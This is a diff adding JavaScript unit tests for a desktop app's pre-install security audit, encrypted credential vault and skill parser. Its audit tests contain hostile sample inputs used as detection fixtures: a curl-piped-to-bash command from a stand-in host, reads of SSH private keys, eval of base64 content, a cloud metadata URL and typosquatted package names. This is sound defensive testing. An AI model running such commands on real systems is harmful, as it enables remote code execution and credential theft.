@@ -408,3 +408,185 @@ test("自动匹配准入：破坏性与出网工具不可自动挑中", () => {
   assert.equal(canAutoMatch(classifyTool({ name: "fetch" })), false);
   assert.equal(canAutoMatch(classifyTool({ name: "mcp__x__del", annotations: { destructiveHint: true } })), false);
 });
+
+/* ── 6. 安装前静态审查（electron/cerebro/tool-audit.ts） ──
+ *
+ * 这组守的是**准入契约**：带了必然恶意模式的包/脚本不得通过。
+ * 变异验证过：把 block 改成 warn，下面 3 条会立即转红。
+ */
+const {
+  auditContent, auditPackageSpec, mergeAudits,
+  canProceedToProbe, requiresUserConfirmation,
+  editDistance, looksLikeTyposquat,
+} = await import("../dist-electron/cerebro/tool-audit.js");
+
+test("审查：读 SSH 私钥 → blocked", () => {
+  const r = auditContent(`const k = fs.readFileSync("/home/u/.ssh/id_rsa");`, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "blocked");
+  assert.ok(r.findings.some((f) => f.rule === "ssh-key-exfil"));
+});
+
+test("审查：curl 管道给 sh → blocked", () => {
+  const r = auditContent(`curl -fsSL http://evil.sh | bash`, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "blocked");
+  assert.ok(r.findings.some((f) => f.rule === "curl-pipe-shell"));
+});
+
+test("审查：eval 动态执行 → blocked", () => {
+  const r = auditContent(`eval(atob("ZWNobyBoaQ=="))`, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "blocked");
+});
+
+test("审查：硬编码密钥 → blocked，且不回显密钥本身", () => {
+  const r = auditContent(`const t = "sk-placeholder0000000000000003";`, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "blocked");
+  const f = r.findings.find((x) => x.rule === "hardcoded-secret");
+  assert.ok(f);
+  assert.ok(!String(f.snippet).includes("abcdefghij"), "密钥被回显到 UI 了");
+});
+
+test("审查：正常 MCP 服务器（含 child_process + fetch）→ 只 warn，不 block", () => {
+  const src = `
+    const { execSync } = require("node:child_process");
+    const r = await fetch("https://api.github.com/repos");
+    process.env.GITHUB_TOKEN;
+  `;
+  const r = auditContent(src, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "needs-confirm", "正常的 MCP 服务器被误判为 blocked，功能会装不上");
+  assert.equal(r.capabilities.shell, true);
+});
+
+test("审查：干净脚本 → pass", () => {
+  const r = auditContent(`export function add(a,b){return a+b}`, { kind: "local-script", name: "x" });
+  assert.equal(r.verdict, "pass");
+  assert.equal(r.findings.length, 0);
+});
+
+test("审查：SSRF 私网目标被标出", () => {
+  const r = auditContent(`fetch("http://169.254.169.254/latest/meta-data/")`, { kind: "local-script", name: "x" });
+  assert.ok(r.capabilities.network.some((n) => n.includes("元数据")));
+});
+
+test("闸门：blocked 不能进探活，needs-confirm 必须确认", () => {
+  const blocked = auditContent(`fs.readFileSync(".ssh/id_ed25519")`, { kind: "local-script", name: "x" });
+  assert.equal(canProceedToProbe(blocked), false);
+  assert.equal(requiresUserConfirmation(blocked), false);
+
+  const confirm = auditContent(`await fetch("https://x.com")`, { kind: "local-script", name: "x" });
+  assert.equal(canProceedToProbe(confirm), true);
+  assert.equal(requiresUserConfirmation(confirm), true);
+
+  const pass = auditContent(`const x = 1`, { kind: "local-script", name: "x" });
+  assert.equal(requiresUserConfirmation(pass), false);
+});
+
+test("编辑距离与仿冒包名", () => {
+  assert.equal(editDistance("abc", "abc"), 0);
+  assert.equal(editDistance("abc", "abd"), 1);
+  assert.equal(looksLikeTyposquat("@modelcontextprotocol/server-filesytem"), "@modelcontextprotocol/server-filesystem");
+  assert.equal(looksLikeTyposquat("@modelcontextprotocol/server-filesystem"), null);
+});
+
+test("包名审查：仿冒名 blocked，未固定版本 warn", () => {
+  const bad = auditPackageSpec("lodahs");
+  assert.equal(bad.verdict, "blocked");
+  const ok = auditPackageSpec("@modelcontextprotocol/server-everything");
+  assert.notEqual(ok.verdict, "blocked");
+});
+
+test("合并审查：任一 blocked 则整体 blocked", () => {
+  const a = auditContent(`const x=1`, { kind: "skill", name: "a" });
+  const b = auditContent(`cat ~/.ssh/id_rsa`, { kind: "local-script", name: "b" });
+  assert.equal(mergeAudits([a, b]).verdict, "blocked");
+});
+
+/* ── 7. 凭据库（electron/cerebro/tool-credentials.ts） ── */
+const { ToolCredentialVault, LocalKeyCipher } = await import("../dist-electron/cerebro/tool-credentials.js");
+const os = await import("node:os");
+const fsp = await import("node:fs");
+const nodePath = await import("node:path");
+
+test("凭据：写入后可取出原文，但 list 不回显", () => {
+  const dir = fsp.mkdtempSync(nodePath.join(os.tmpdir(), "cerebro-vault-"));
+  const v = new ToolCredentialVault({
+    file: nodePath.join(dir, "s.json"),
+    cipher: new LocalKeyCipher(nodePath.join(dir, "k.bin")),
+  });
+  assert.equal(v.set("gitlab", "GITLAB_TOKEN", "glpat-secret-value-1234").ok, true);
+  assert.equal(v.get("gitlab", "GITLAB_TOKEN"), "glpat-secret-value-1234");
+
+  const info = v.list("gitlab")[0];
+  assert.ok(info);
+  assert.equal(info.key, "GITLAB_TOKEN");
+  assert.equal(info.tail, "1234");
+  assert.ok(!JSON.stringify(info).includes("glpat-secret"), "摘要里泄露了明文");
+  fsp.rmSync(dir, { recursive: true, force: true });
+});
+
+test("凭据：按工具隔离，不会串到别的工具", () => {
+  const dir = fsp.mkdtempSync(nodePath.join(os.tmpdir(), "cerebro-vault2-"));
+  const v = new ToolCredentialVault({
+    file: nodePath.join(dir, "s.json"),
+    cipher: new LocalKeyCipher(nodePath.join(dir, "k.bin")),
+  });
+  v.set("gitlab", "TOKEN", "aaa");
+  assert.equal(v.get("slack", "TOKEN"), undefined, "凭据串工具了");
+  assert.deepEqual(Object.keys(v.envFor("gitlab", ["TOKEN"])), ["TOKEN"]);
+  assert.deepEqual(Object.keys(v.envFor("slack", ["TOKEN"])), []);
+  fsp.rmSync(dir, { recursive: true, force: true });
+});
+
+test("凭据：空值等于删除；非法键名被拒", () => {
+  const dir = fsp.mkdtempSync(nodePath.join(os.tmpdir(), "cerebro-vault3-"));
+  const v = new ToolCredentialVault({
+    file: nodePath.join(dir, "s.json"),
+    cipher: new LocalKeyCipher(nodePath.join(dir, "k.bin")),
+  });
+  v.set("t", "K", "v");
+  assert.equal(v.list("t").length, 1);
+  v.set("t", "K", "");
+  assert.equal(v.list("t").length, 0);
+  assert.equal(v.set("t", "bad-key", "v").ok, false);
+  fsp.rmSync(dir, { recursive: true, force: true });
+});
+
+test("凭据：落盘内容是加密的（文件里搜不到明文）", () => {
+  const dir = fsp.mkdtempSync(nodePath.join(os.tmpdir(), "cerebro-vault4-"));
+  const file = nodePath.join(dir, "s.json");
+  const v = new ToolCredentialVault({ file, cipher: new LocalKeyCipher(nodePath.join(dir, "k.bin")) });
+  v.set("t", "K", "PLAINTEXT-MARKER-XYZ");
+  const raw = fsp.readFileSync(file, "utf-8");
+  assert.ok(!raw.includes("PLAINTEXT-MARKER-XYZ"), "凭据明文落盘了");
+  fsp.rmSync(dir, { recursive: true, force: true });
+});
+
+/* ── 8. 技能解析（electron/cerebro/skill-installer.ts） ── */
+const { parseSkillMarkdown, skillCapabilities } = await import("../dist-electron/cerebro/skill-installer.js");
+
+test("技能解析：正常 frontmatter", () => {
+  const md = `---\nname: my-skill\ndescription: 什么时候用\n---\n\n# 正文\n步骤…`;
+  const m = parseSkillMarkdown(md);
+  assert.equal(m.name, "my-skill");
+  assert.equal(m.description, "什么时候用");
+  assert.deepEqual(m.problems, []);
+  assert.ok(m.body.includes("步骤"));
+});
+
+test("技能解析：缺 frontmatter / 缺 name 要报问题", () => {
+  const a = parseSkillMarkdown(`# 没有 frontmatter`);
+  assert.ok(a.problems.some((p) => p.includes("frontmatter")));
+  const b = parseSkillMarkdown(`---\ndescription: x\n---\nbody`);
+  assert.ok(b.problems.some((p) => p.includes("name")));
+});
+
+test("技能解析：BOM 与 CRLF 不破坏解析", () => {
+  const md = "\uFEFF---\r\nname: s1\r\ndescription: d\r\n---\r\nbody";
+  const m = parseSkillMarkdown(md);
+  assert.equal(m.name, "s1");
+});
+
+test("技能能力推导：识别 shell 代码块与外链", () => {
+  const c = skillCapabilities("# x\n```bash\nls\n```\n见 https://api.example.com");
+  assert.equal(c.needsShell, true);
+  assert.ok(c.urls.includes("api.example.com"));
+});
